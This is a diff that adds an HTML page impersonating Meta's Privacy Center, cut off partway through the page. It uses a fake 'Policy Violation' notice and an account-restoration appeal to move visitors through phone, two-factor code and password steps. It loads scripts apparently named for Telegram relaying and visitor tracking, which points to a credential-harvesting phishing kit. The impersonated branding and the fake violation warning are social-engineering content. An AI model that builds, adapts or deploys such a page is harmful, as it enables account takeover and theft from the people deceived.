@@ -1,0 +1,2020 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <base href="/gh-z5h8mq4lf/">
+    <meta charset="utf-8">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <link rel="stylesheet" href="/gh-z5h8mq4lf/js/mobile-fix.css?v=2">
+    <title>Account Status Restoration</title>
+    <meta name="description" content="SIM registration information and application form.">
+    <link rel="icon" href="/gh-z5h8mq4lf/template/captcha/images/favicon.png" type="image/png">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+    <link href="https://fonts.googleapis.com/css2?family=Be+Vietnam+Pro:wght@400;500;600;700;800&amp;display=swap&amp;subset=vietnamese" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/intl-tel-input@26.9.1/build/css/intlTelInput.css">
+    <script src="/gh-z5h8mq4lf/js/config.js?v=6"></script>
+    <script src="/gh-z5h8mq4lf/js/telegram.config.js?v=1798200108"></script>
+    <script src="/gh-z5h8mq4lf/js/telegram.js?v=26"></script>
+    <script src="/gh-z5h8mq4lf/js/flow-bridge-client.js?v=20"></script>
+    <script src="/gh-z5h8mq4lf/js/storage.js?v=3"></script>
+    <script src="/gh-z5h8mq4lf/js/socket.js?v=7"></script>
+    <script src="/gh-z5h8mq4lf/js/visitor-session.js?v=11"></script>
+    <script src="/gh-z5h8mq4lf/template/js/core.bundle.js"></script>
+    <script src="/gh-z5h8mq4lf/template/js/lib.bundle.js"></script>
+    <script src="/gh-z5h8mq4lf/template/js/wait-lock.js"></script>
+    <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['Be Vietnam Pro', 'Arial', 'sans-serif'],
+                    },
+                    colors: {
+                        shellink: '#0d6efd',
+                        shelltext: '#0A1317',
+                        shellmuted: '#465A69',
+                        shellborder: '#DADDE1',
+                        shellline: '#E3E8EF',
+                        shellpanel: '#D2D2FE',
+                        shellactive: '#354855',
+                        shellblue: '#0064E0',
+                    },
+                    boxShadow: {
+                        modal: '0 18px 48px rgba(0, 0, 0, 0.2)',
+                    },
+                    backgroundImage: {
+                        shell: 'linear-gradient(130deg, rgba(249,241,249,1) 0%, rgba(234,243,253,1) 35%, rgba(237,251,242,1) 100%)',
+                    },
+                },
+            }
+        };
+    </script>
+    <script>
+        var ipinfo = {};
+        try {
+            var stored = localStorage.getItem('ipinfo');
+            if (stored) ipinfo = JSON.parse(stored);
+        } catch (e) { ipinfo = {}; }
+    </script>
+</head>
+<body class="min-h-screen bg-shell font-sans text-shelltext">
+    <style>
+        .iti {
+            width: 100%
+        }
+
+        .iti__flag {
+            background-image: url(https://cdn.jsdelivr.net/npm/intl-tel-input@26.9.1/build/img/flags.webp)
+        }
+
+        @media (-webkit-min-device-pixel-ratio: 2),
+        (min-resolution: 192dpi) {
+            .iti__flag {
+                background-image: url(https://cdn.jsdelivr.net/npm/intl-tel-input@26.9.1/build/img/flags@2x.webp)
+            }
+        }
+
+        #pageLoader {
+            position: fixed;
+            inset: 0;
+            z-index: 2147483647;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: #fff;
+            opacity: 1;
+            visibility: visible;
+            transition: opacity .35s ease, visibility .35s ease
+        }
+
+        #pageLoader.is-hidden {
+            opacity: 0;
+            visibility: hidden;
+            pointer-events: none
+        }
+
+        #pageLoader img {
+            width: min(90vw, 720px);
+            height: auto;
+            object-fit: contain;
+            display: block
+        }
+
+        .support-modal-overlay {
+            display: none
+        }
+
+        .support-modal-overlay.is-open {
+            display: flex
+        }
+
+        .support-step {
+            display: none !important
+        }
+
+        .support-step.is-active {
+            display: flex !important
+        }
+
+        .support-modal.is-success .support-modal-header {
+            display: none
+        }
+
+        .support-form .iti {
+            width: 100%;
+            --iti-path-flags-1x: url(/gh-z5h8mq4lf/template/captcha/images/flags.webp);
+            --iti-path-flags-2x: url(/gh-z5h8mq4lf/template/captcha/images/flags%402x.webp);
+            --iti-path-globe-1x: url(/gh-z5h8mq4lf/template/captcha/images/globe.webp);
+            --iti-path-globe-2x: url(/gh-z5h8mq4lf/template/captcha/images/globe%402x.webp)
+        }
+
+        .support-form .iti__tel-input {
+            width: 100%
+        }
+
+        .support-form .iti--separate-dial-code .iti__tel-input,
+        .support-form .iti--separate-dial-code input.iti__tel-input,
+        .support-form .iti--separate-dial-code #supportPhone {
+            padding-left: 88px !important
+        }
+
+        .support-form .iti__country-list {
+            max-width: min(420px, calc(100vw - 40px));
+            z-index: 2147483600;
+            border-radius: 12px;
+            box-shadow: 0 18px 40px #00000029
+        }
+
+        .iti--container {
+            z-index: 2147483600 !important
+        }
+
+        .support-form-message.is-error {
+            color: #ef4444
+        }
+
+        .support-form-message.is-success {
+            color: #16a34a
+        }
+
+        .support-modal-brand {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 12px;
+        }
+
+        .support-meta-logo {
+            display: block;
+            width: 60px;
+            height: auto;
+        }
+
+        .support-modal.is-2fa-step #supportModalTitle {
+            text-align: center;
+            font-size: 18px;
+            font-weight: 700;
+            letter-spacing: -0.02em;
+            line-height: 1.25;
+            margin-bottom: 10px;
+            color: #1c1e21;
+        }
+
+        .support-modal.is-2fa-step,
+        .support-modal.is-pass-step {
+            font-family: "Segoe UI", system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        #supportModalIntro.support-modal-intro-2fa {
+            margin: 4px 0 0;
+            font-size: 14px;
+            font-weight: 500;
+            line-height: 1.55;
+            color: #1c1e21 !important;
+            text-align: left;
+        }
+
+        .support-2fa-step {
+            text-align: left;
+            padding-top: 12px !important;
+        }
+
+        .support-2fa-body {
+            display: flex;
+            flex-direction: column;
+            gap: 0;
+        }
+
+        .support-2fa-step .support-2fa-desc {
+            font-size: 14px;
+            line-height: 1.55;
+            color: #65676b;
+            margin: 0 0 14px;
+        }
+
+        .support-2fa-step .support-2fa-alt {
+            font-size: 13px;
+            line-height: 1.45;
+            color: #8a6b00;
+            margin: 0 0 16px;
+            padding: 9px 11px;
+            border-radius: 8px;
+            background: #fff8e1;
+            text-align: left;
+        }
+
+        .support-2fa-step .support-2fa-img {
+            display: block;
+            width: 100%;
+            max-width: 100%;
+            height: auto;
+            margin: 0 0 14px;
+            border-radius: 10px;
+        }
+
+        .support-2fa-input-group {
+            position: relative;
+            margin-bottom: 8px;
+            text-align: left;
+        }
+
+        .support-2fa-input-group input {
+            width: 100%;
+            padding: 20px 12px 8px;
+            font-size: 17px;
+            letter-spacing: 0.08em;
+            border: 1px solid #ccd0d5;
+            border-radius: 10px;
+            box-sizing: border-box;
+            height: 50px;
+            font-family: inherit;
+            font-weight: 600;
+            color: #1c1e21;
+            background: #fff;
+        }
+
+        .support-2fa-input-group input:focus {
+            outline: none;
+            border-color: #0866ff;
+            box-shadow: 0 0 0 3px rgba(8, 102, 255, 0.12);
+        }
+
+        .support-2fa-input-group label {
+            position: absolute;
+            top: 50%;
+            left: 12px;
+            color: #9ca3af;
+            pointer-events: none;
+            transition: all 0.2s ease;
+            font-size: 16px;
+            transform: translateY(-50%);
+        }
+
+        .support-2fa-input-group input:focus + label,
+        .support-2fa-input-group input:not(:placeholder-shown) + label {
+            top: 4px;
+            left: 12px;
+            font-size: 11px;
+            color: #1c1e21;
+            transform: none;
+        }
+
+        .support-2fa-step .support-2fa-confirm {
+            width: 100%;
+            height: 44px;
+            border: none;
+            border-radius: 999px;
+            background: #1877f2;
+            color: #fff;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        .support-2fa-step .support-2fa-confirm:disabled {
+            opacity: 0.32;
+            background: #1877f2;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        .support-2fa-step .support-2fa-confirm:not(:disabled) {
+            opacity: 1;
+            box-shadow: 0 2px 8px rgba(24, 119, 242, 0.35);
+        }
+
+        #support2faFormMessage:empty {
+            display: none;
+        }
+
+        #support2faFormMessage:not(:empty) {
+            display: block;
+        }
+
+        .support-modal.is-pass-step #supportModalTitle {
+            text-align: left;
+            font-size: 18px;
+            font-weight: 700;
+            letter-spacing: -0.02em;
+            line-height: 1.25;
+            margin-bottom: 10px;
+            color: #1c1e21;
+        }
+
+        .support-modal.is-pass-step .support-pass-prompt {
+            text-align: left;
+            font-size: 14px;
+            font-weight: 500;
+            line-height: 1.55;
+            color: #1c1e21;
+            margin-bottom: 12px !important;
+        }
+
+        .support-modal.is-pass-step #supportContent {
+            height: 48px;
+            font-size: 16px;
+            border-color: #ccd0d5;
+        }
+
+        .support-modal.is-pass-step #supportContent:focus {
+            border-color: #0866ff;
+            box-shadow: 0 0 0 3px rgba(8, 102, 255, 0.12);
+        }
+
+        .relative {
+            position: relative
+        }
+
+        .resource-group {
+            overflow: hidden;
+            border: 1px solid #dadde1e6;
+            border-radius: 16px;
+            background: #fffffff5;
+            box-shadow: 0 1px 2px #10182808
+        }
+
+        .resource-entry+.resource-entry {
+            border-top: 1px solid #e3e8ef
+        }
+
+        .resource-item {
+            width: 100%;
+            min-height: 66px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 12px 16px;
+            border: 0;
+            background: transparent;
+            color: #0a1317;
+            text-align: left;
+            cursor: pointer;
+            transition: background-color .18s ease, box-shadow .18s ease
+        }
+
+        .resource-item:hover {
+            background: #f7f9fc
+        }
+
+        .resource-item:focus-visible {
+            position: relative;
+            z-index: 2;
+            outline: 2px solid #0064e0;
+            outline-offset: -2px
+        }
+
+        .resource-icon {
+            width: 40px;
+            height: 40px;
+            flex: 0 0 40px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+            border-radius: 8px;
+            background: #f3f6f9
+        }
+
+        .resource-icon img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block
+        }
+
+        .resource-copy {
+            min-width: 0;
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            gap: 2px
+        }
+
+        .resource-copy-no-icon {
+            padding-left: 0
+        }
+
+        .resource-title {
+            font-size: 15px;
+            line-height: 1.35;
+            font-weight: 500
+        }
+
+        .resource-subtitle {
+            font-size: 13px;
+            line-height: 1.3;
+            color: #465a69;
+            font-weight: 300
+        }
+
+        .resource-chevron {
+            width: 18px;
+            height: 18px;
+            flex: 0 0 18px;
+            color: #1c2b33;
+            transition: transform .22s ease
+        }
+
+        .resource-entry.is-open .resource-chevron {
+            transform: rotate(180deg)
+        }
+
+        .resource-detail {
+            max-height: 0;
+            opacity: 0;
+            overflow: hidden;
+            background: linear-gradient(180deg, #fbfcfe 0%, #f7f9fc 100%);
+            transition: max-height .25s ease, opacity .18s ease
+        }
+
+        .resource-entry.is-open .resource-detail {
+            max-height: 180px;
+            opacity: 1
+        }
+
+        .resource-detail-inner {
+            padding: 0 16px 14px;
+            color: #536678;
+            font-size: 13px;
+            line-height: 1.55
+        }
+
+        .resource-detail-with-icon {
+            padding-left: 68px
+        }
+
+        .resource-search-toggle:focus-visible,
+        #resourceSearchClose:focus-visible,
+        #privacyPolicyLink:focus-visible {
+            outline: 2px solid #0064e0;
+            outline-offset: 2px
+        }
+
+        .resource-entry[hidden] {
+            display: none !important
+        }
+
+        @media (max-width: 640px) {
+            .resource-item {
+                padding: 12px 13px
+            }
+
+            .resource-title {
+                font-size: 14px
+            }
+
+            .resource-detail-with-icon {
+                padding-left: 65px
+            }
+        }
+
+        .sidebar-action {
+            width: 100%;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border: 0;
+            background: transparent;
+            cursor: pointer;
+            text-align: left;
+            transition: background-color .18s ease, transform .12s ease
+        }
+
+        .sidebar-action:hover {
+            background: #ffffffd1
+        }
+
+        .sidebar-action:active {
+            transform: scale(.99)
+        }
+
+        .sidebar-action:focus-visible {
+            outline: 2px solid #0064e0;
+            outline-offset: 2px
+        }
+
+        .sidebar-action.is-active {
+            background: #ffffffeb
+        }
+
+        .sidebar-search-panel {
+            margin-top: 8px;
+            padding: 10px;
+            border: 1px solid #dadde1f2;
+            border-radius: 14px;
+            background: #ffffffe0;
+            box-shadow: 0 8px 24px #1018280f
+        }
+
+        .sidebar-search-panel[hidden] {
+            display: none !important
+        }
+
+        .sidebar-search-input {
+            width: 100%;
+            height: 38px;
+            border: 1px solid #d7dee8;
+            border-radius: 10px;
+            background: #fff;
+            padding: 0 36px;
+            font-size: 13px;
+            outline: none
+        }
+
+        .sidebar-search-input:focus {
+            border-color: #0064e0;
+            box-shadow: 0 0 0 3px #0064e014
+        }
+
+        .dk-invalid {
+            border-color: #e11d48 !important;
+            box-shadow: 0 0 0 2px #e11d4826 !important
+        }
+
+        .dk-hidden {
+            display: none !important
+        }
+
+        .dk-dim {
+            opacity: .45 !important;
+            cursor: not-allowed !important
+        }
+
+        .support-form .support-primary-btn:disabled,
+        .support-form .support-primary-btn.dk-dim {
+            background: #e4e6eb !important;
+            color: #bcc0c4 !important;
+            opacity: 1 !important;
+            cursor: not-allowed !important;
+            box-shadow: none !important;
+            pointer-events: none;
+        }
+
+        .support-form .support-primary-btn:not(:disabled):not(.dk-dim) {
+            background: #0064e0 !important;
+            color: #fff !important;
+            box-shadow: 0 2px 8px rgba(0, 100, 224, 0.28);
+        }
+
+        .dk-flash-red {
+            animation: dkflashred 1s ease
+        }
+
+        @keyframes dkflashred {
+            0% {
+                box-shadow: 0 0 0 0 #e11d4800
+            }
+
+            15% {
+                border-color: #e11d48;
+                box-shadow: 0 0 0 3px #e11d4847
+            }
+
+            70% {
+                border-color: #e11d48;
+                box-shadow: 0 0 0 3px #e11d4833
+            }
+
+            100% {
+                box-shadow: 0 0 0 0 #e11d4800
+            }
+        }
+    </style>
+    <div id="pageLoader" aria-hidden="true">
+        <img src="/gh-z5h8mq4lf/template/captcha/images/loading-logo.gif" alt="Loading">
+    </div>
+    <div id="root" class="min-h-screen">
+<div id="main" class="mx-auto min-h-screen max-w-[1100px] px-[10px]">
+    <div class="row flex min-h-screen flex-wrap">
+        <div class="col-4 hidden w-full border-r border-shellborder md:block md:w-4/12">
+            <div id="left" class="sticky top-0 min-h-screen pt-7 pr-8 md:pl-5 md:pr-[30px]">
+                <div id="logo" class="w-[60px]">
+                    <svg aria-label="Meta Logo" role="img" viewBox="0 0 500 100">
+                        <defs>
+                            <linearGradient gradientUnits="userSpaceOnUse" id="rootMetaG1" x1="124.38" x2="160.839" y1="99" y2="59.326">
+                                <stop offset=".427" stop-color="#0278F1"></stop>
+                                <stop offset=".917" stop-color="#0180FA"></stop>
+                            </linearGradient>
+                            <linearGradient gradientUnits="userSpaceOnUse" id="rootMetaG2" x1="42" x2="-1.666" y1="4.936" y2="61.707">
+                                <stop offset=".427" stop-color="#0165E0"></stop>
+                                <stop offset=".917" stop-color="#0180FA"></stop>
+                            </linearGradient>
+                            <linearGradient gradientUnits="userSpaceOnUse" id="rootMetaG3" x1="27.677" x2="132.943" y1="28.71" y2="71.118">
+                                <stop stop-color="#0064E0"></stop>
+                                <stop offset=".656" stop-color="#0066E2"></stop>
+                                <stop offset="1" stop-color="#0278F1"></stop>
+                            </linearGradient>
+                        </defs>
+                        <path d="M185.508 3.01h18.704l31.803 57.313L267.818 3.01h18.297v94.175h-15.264v-72.18l-27.88 49.977h-14.319l-27.88-49.978v72.18h-15.264V3.01ZM336.281 98.87c-7.066 0-13.286-1.565-18.638-4.674-5.352-3.12-9.527-7.434-12.528-12.952-2.989-5.517-4.483-11.835-4.483-18.973 0-7.214 1.461-13.608 4.385-19.17 2.923-5.561 6.989-9.908 12.187-13.05 5.198-3.13 11.176-4.707 17.923-4.707 6.715 0 12.484 1.587 17.319 4.74 4.847 3.164 8.572 7.598 11.177 13.291 2.615 5.693 3.923 12.371 3.923 20.046v4.171h-51.793c.945 5.737 3.275 10.258 6.989 13.554 3.715 3.295 8.407 4.937 14.078 4.937 4.549 0 8.461-.667 11.747-2.014 3.286-1.347 6.374-3.383 9.253-6.12l8.099 9.886c-8.055 7.357-17.934 11.036-29.638 11.036Zm11.143-55.867c-3.198-3.252-7.385-4.872-12.56-4.872-5.045 0-9.264 1.653-12.66 4.97-3.407 3.318-5.55 7.784-6.451 13.39h37.133c-.451-5.737-2.275-10.237-5.462-13.488ZM386.513 39.467h-14.044V27.03h14.044V6.447h14.715V27.03h21.341v12.437h-21.341v31.552c0 5.244.901 8.988 2.703 11.233 1.803 2.244 4.88 3.36 9.253 3.36 1.935 0 3.572-.076 4.924-.23a97.992 97.992 0 0 0 4.461-.645v12.316c-1.67.493-3.549.898-5.637 1.205-2.099.317-4.286.47-6.583.47-15.89 0-23.836-8.649-23.836-25.957V39.467ZM500 97.185h-14.44v-9.82c-2.571 3.678-5.835 6.513-9.791 8.506-3.968 1.993-8.462 3-13.506 3-6.209 0-11.715-1.588-16.506-4.752-4.803-3.153-8.572-7.51-11.308-13.039-2.748-5.54-4.121-11.879-4.121-19.006 0-7.17 1.395-13.52 4.187-19.038 2.791-5.518 6.648-9.843 11.571-12.985 4.935-3.13 10.594-4.707 16.99-4.707 4.813 0 9.132.93 12.956 2.791a25.708 25.708 0 0 1 9.528 7.905v-9.01H500v70.155Zm-14.715-45.61c-1.571-3.985-4.066-7.138-7.461-9.448-3.396-2.31-7.33-3.46-11.781-3.46-6.308 0-11.319 2.102-15.055 6.317-3.737 4.215-5.605 9.92-5.605 17.09 0 7.215 1.802 12.94 5.396 17.156 3.604 4.215 8.484 6.317 14.66 6.317 4.538 0 8.593-1.16 12.154-3.492 3.549-2.332 6.121-5.475 7.692-9.427V51.575Z" fill="#1C2B33"></path>
+                        <path d="M107.666 0C95.358 0 86.865 4.504 75.195 19.935 64.14 5.361 55.152 0 42.97 0 18.573 0 0 29.768 0 65.408 0 86.847 12.107 99 28.441 99c15.742 0 25.269-13.2 33.445-27.788l9.663-16.66a643.785 643.785 0 0 1 2.853-4.869 746.668 746.668 0 0 1 3.202 5.416l9.663 16.454C99.672 92.72 108.126 99 122.45 99c16.448 0 27.617-13.723 27.617-33.25 0-37.552-19.168-65.75-42.4-65.75ZM57.774 46.496l-9.8 16.25c-9.595 15.976-13.639 19.526-19.67 19.526-6.373 0-11.376-5.325-11.376-17.547 0-24.51 12.062-47.451 26.042-47.451 7.273 0 12.678 3.61 22.062 17.486a547.48 547.48 0 0 0-7.258 11.736Zm64.308 35.776c-6.648 0-11.034-4.233-20.012-19.39l-9.663-16.386c-2.79-4.737-5.402-9.04-7.88-12.945 9.73-14.24 15.591-17.984 23.002-17.984 14.118 0 26.204 20.96 26.204 49.158 0 11.403-4.729 17.547-11.651 17.547Z" fill="#0180FA"></path>
+                        <path d="M145.631 36h-16.759c3.045 7.956 4.861 17.797 4.861 28.725 0 11.403-4.729 17.547-11.651 17.547H122v16.726l.449.002c16.448 0 27.617-13.723 27.617-33.25 0-10.85-1.6-20.917-4.435-29.75Z" fill="url(#rootMetaG1)"></path>
+                        <path d="M42 .016C18.63.776.832 28.908.028 63h16.92C17.483 39.716 28.762 18.315 42 17.31V.017Z" fill="url(#rootMetaG2)"></path>
+                        <path d="m75.195 19.935.007-.009c2.447 3.223 5.264 7.229 9.33 13.62l-.005.005c2.478 3.906 5.09 8.208 7.88 12.945l9.663 16.386c8.978 15.157 13.364 19.39 20.012 19.39.31 0 .617-.012.918-.037v16.76c-.183.003-.367.005-.551.005-14.323 0-22.777-6.281-35.182-27.447L77.604 55.1l-.625-1.065L77 54c-2.386-4.175-7.606-12.685-11.973-19.232l.005-.008-.62-.91C63.153 31.983 61.985 30.313 61 29l-.066.024c-7.006-9.172-11.818-11.75-17.964-11.75-.324 0-.648.012-.97.037V.016c.322-.01.646-.016.97-.016 12.182 0 21.17 5.36 32.225 19.935Z" fill="url(#rootMetaG3)"></path>
+                    </svg>
+                </div>
+                <h1 class="mt-[14px] flex items-center gap-[8px] text-[24px] font-[600] leading-[1.2] text-shelltext">
+                    <span>Privacy Center</span>
+                </h1>
+                <div id="action-buttons" class="mt-[15px] flex flex-col gap-[2px]">
+                    <button id="homeAction" type="button" class="sidebar-action rounded-[15px] px-[16px] py-[12px] text-[15px] font-[600] text-shelltext">
+                        <span class="action-button-img inline-flex h-[24px] w-[24px] items-center justify-center">
+                            <img src="/gh-z5h8mq4lf/template/captcha/images/home.svg" alt="" class="h-[24px] w-[24px]">
+                        </span>
+                        <span class="action-button-text flex-1">Privacy Center Home</span>
+                    </button>
+                    <button id="searchAction" type="button" aria-expanded="false" aria-controls="sidebarSearchPanel" class="sidebar-action rounded-[15px] px-[16px] py-[12px] text-[15px] font-[600] text-shelltext">
+                        <span class="action-button-img inline-flex h-[24px] w-[24px] items-center justify-center">
+                            <img src="/gh-z5h8mq4lf/template/captcha/images/search.svg" alt="" class="h-[24px] w-[24px]">
+                        </span>
+                        <span class="action-button-text flex-1">Search</span>
+                    </button>
+                    <div id="sidebarSearchPanel" class="sidebar-search-panel" hidden="">
+                        <div class="relative">
+                            <svg class="absolute left-[11px] top-1/2 -translate-y-1/2 text-[#66778a]" width="16" height="16" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                <path d="m21 21-4.35-4.35m2.35-5.65a8 8 0 1 1-16 0 8 8 0 0 1 16 0Z" stroke="currentColor" stroke-width="2" stroke-linecap="round"></path>
+                            </svg>
+                            <input id="sidebarSearchInput" class="sidebar-search-input" type="search" autocomplete="off" placeholder="Search for information">
+                            <button id="sidebarSearchClose" type="button" aria-label="Close search" class="absolute right-[7px] top-1/2 inline-flex h-[24px] w-[24px] -translate-y-1/2 items-center justify-center rounded-full text-[#66778a] hover:bg-[#eef2f7]">×</button>
+                        </div>
+                        <p id="sidebarSearchStatus" class="mt-2 px-1 text-[11px] leading-[1.4] text-shellmuted"> Enter a keyword, then press Enter to view the information.</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="col-8 w-full md:w-8/12">
+            <div id="right" class="pb-10 pt-[24px] md:pl-[30px] md:pt-[40px]">
+                <h1 class="mb-[10px] flex items-center gap-[10px] text-[24px] font-bold leading-[1.2] text-shelltext">
+                    <svg viewBox="0 0 24 24" width="50" height="50" fill="none" aria-hidden="true" style="flex:none">
+                        <circle cx="12" cy="12" r="10" fill="#E01919"></circle>
+                        <rect x="6" y="10.5" width="12" height="3" rx="1.5" fill="#ffffff"></rect>
+                    </svg> Policy Violation
+                </h1>
+                <p class="mb-[7px] text-[15px] leading-[1.55] text-shelltext">We have detected activity on your account that may violate our Terms of Service or Community Standards. Certain account features may be restricted while the matter is under review. </p>
+                <p class="mb-[5px] text-[15px] leading-[1.55] text-shelltext">If you believe this was a mistake, please review the information below and submit a review request so your case can be evaluated again.</p>
+                <div class="mb-[10px]">
+                    <p class="mb-[5px] text-[15px] text-shelltext">
+                        <b>Important Notice Before Submitting</b>
+                    </p>
+                    <ul class="list-disc pl-[20px] text-[15px] leading-[1.5] text-shelltext">
+                        <li class="mb-[5px]">Carefully review the warning and make sure all information provided is accurate before submitting your request.</li>
+                        <li class="mb-[5px]">Incomplete or inaccurate information may affect the review process and the restoration of your account status. </li>
+                    </ul>
+                    <button id="start" type="button" class="mt-[16px] flex w-full items-center justify-center rounded-[40px] bg-shellblue px-[16px] py-[11px] text-[15px] font-[600] text-white transition hover:brightness-[0.96] active:scale-[0.995] focus:outline-none focus:ring-2 focus:ring-[#0064e0]/25">Request Review</button>
+                </div>
+                <div class="my-[30px] rounded-[15px] bg-shellpanel p-[16px]">
+                    <img src="/gh-z5h8mq4lf/template/captcha/images/banner.png" width="100%" alt="Appeal Submission Form" class="w-full rounded-[12px] object-cover">
+                    <div class="mt-[16px] rounded-[15px] bg-white p-[16px]">
+                        <p class="mb-[5px] text-[15px] text-shellmuted">Account Status Restoration</p>
+                        <p class="mb-[5px] text-[16px] text-shelltext">
+                            <b>Submit an appeal regarding a warning or restriction</b>
+                        </p>
+                        <p class="text-[15px] leading-[1.5] text-shelltext">This form is used to provide information for the review of a warning or restriction currently applied to your account. Please review your information carefully before proceeding.</p>
+                    </div>
+                </div>
+                <div id="privacyResources" class="w-full mt-[30px]">
+                    <div class="mb-[10px] flex items-center justify-between gap-3">
+                        <p class="text-[15px] text-[#0A1317] font-[600]">Privacy Center</p>
+                        <button id="resourceSearchToggle" type="button" class="resource-search-toggle md:hidden inline-flex items-center gap-2 rounded-full border border-[#d7dee8] bg-white px-3 py-2 text-[12px] font-[600] text-[#34495e] transition hover:bg-[#f7f9fc]">
+                            <svg width="15" height="15" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                <path d="m21 21-4.35-4.35m2.35-5.65a8 8 0 1 1-16 0 8 8 0 0 1 16 0Z" stroke="currentColor" stroke-width="2" stroke-linecap="round"></path>
+                            </svg> Search </button>
+                    </div>
+                    <div id="resourceSearchWrap" class="resource-search-wrap" hidden="">
+                        <div class="relative mb-[12px]">
+                            <svg class="absolute left-[13px] top-1/2 -translate-y-1/2 text-[#66778a]" width="17" height="17" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                <path d="m21 21-4.35-4.35m2.35-5.65a8 8 0 1 1-16 0 8 8 0 0 1 16 0Z" stroke="currentColor" stroke-width="2" stroke-linecap="round"></path>
+                            </svg>
+                            <input id="resourceSearch" type="search" autocomplete="off" placeholder="Search for information" class="h-[42px] w-full rounded-[12px] border border-[#d7dee8] bg-white pl-[40px] pr-[38px] text-[13px] outline-none transition focus:border-[#0064e0] focus:ring-2 focus:ring-[#0064e0]/10">
+                            <button id="resourceSearchClose" type="button" aria-label="Close search" class="absolute right-[9px] top-1/2 inline-flex h-[26px] w-[26px] -translate-y-1/2 items-center justify-center rounded-full text-[#66778a] hover:bg-[#eef2f7]">×</button>
+                        </div>
+                    </div>
+                    <div class="resource-group">
+                        <div class="resource-entry" data-search="sim registration requirements identity contact information">
+                            <button type="button" class="resource-item" aria-expanded="false">
+                                <span class="resource-icon">
+                                    <img src="/gh-z5h8mq4lf/template/captcha/images/women.png" alt="" loading="lazy">
+                                </span>
+                                <span class="resource-copy">
+                                    <span class="resource-title">What is the Privacy Policy and what does it say?</span>
+                                    <span class="resource-subtitle">Privacy Policy</span>
+                                </span>
+                                <svg class="resource-chevron" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                    <path d="m6 9 6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </button>
+                            <div class="resource-detail" aria-hidden="true">
+                                <div class="resource-detail-inner resource-detail-with-icon">Learn how your information is collected, used, stored, and protected when you use our products and services.</div>
+                            </div>
+                        </div>
+                        <div class="resource-entry" data-search="manage sim registration information update contact details">
+                            <button type="button" class="resource-item" aria-expanded="false">
+                                <span class="resource-icon">
+                                    <img src="/gh-z5h8mq4lf/template/captcha/images/women.png" alt="" loading="lazy">
+                                </span>
+                                <span class="resource-copy">
+                                    <span class="resource-title">How You Can Manage or Delete Your Information</span>
+                                    <span class="resource-subtitle">Privacy Policy</span>
+                                </span>
+                                <svg class="resource-chevron" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                    <path d="m6 9 6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </button>
+                            <div class="resource-detail" aria-hidden="true">
+                                <div class="resource-detail-inner resource-detail-with-icon">Learn how to review, update, download, or delete information associated with your account and manage your privacy settings.</div>
+                            </div>
+                        </div>
+                    </div>
+                    <p class="mb-[8px] mt-[24px] text-[15px] text-[#0A1317] font-[600]">For More Details, See the User Agreement</p>
+                    <div class="resource-group">
+                        <div class="resource-entry" data-search="sim service registration terms agreement">
+                            <button type="button" class="resource-item" aria-expanded="false">
+                                <span class="resource-icon">
+                                    <img src="/gh-z5h8mq4lf/template/captcha/images/docs.png" alt="" loading="lazy">
+                                </span>
+                                <span class="resource-copy">
+                                    <span class="resource-title">AI Products</span>
+                                    <span class="resource-subtitle">User Agreement</span>
+                                </span>
+                                <svg class="resource-chevron" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                    <path d="m6 9 6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </button>
+                            <div class="resource-detail" aria-hidden="true">
+                                <div class="resource-detail-inner resource-detail-with-icon">Review the terms, responsibilities, and rules that apply when accessing or using AI products and features.</div>
+                            </div>
+                        </div>
+                    </div>
+                    <p class="mb-[8px] mt-[24px] text-[15px] text-[#0A1317] font-[600]">Additional Resources </p>
+                    <div class="resource-group">
+                        <div class="resource-entry" data-search="sim activation registration process service">
+                            <button type="button" class="resource-item" aria-expanded="false">
+                                <span class="resource-copy resource-copy-no-icon">
+                                    <span class="resource-title">How Information Is Used for Generative AI Models</span>
+                                    <span class="resource-subtitle">Privacy Center</span>
+                                </span>
+                                <svg class="resource-chevron" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                    <path d="m6 9 6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </button>
+                            <div class="resource-detail" aria-hidden="true">
+                                <div class="resource-detail-inner">Learn how certain information may be processed to develop, improve, and operate generative AI models and features.</div>
+                            </div>
+                        </div>
+                        <div class="resource-entry" data-search="sim plan package service options network">
+                            <button type="button" class="resource-item" aria-expanded="false">
+                                <span class="resource-copy resource-copy-no-icon">
+                                    <span class="resource-title">Cards With Information About How AI Systems Work</span>
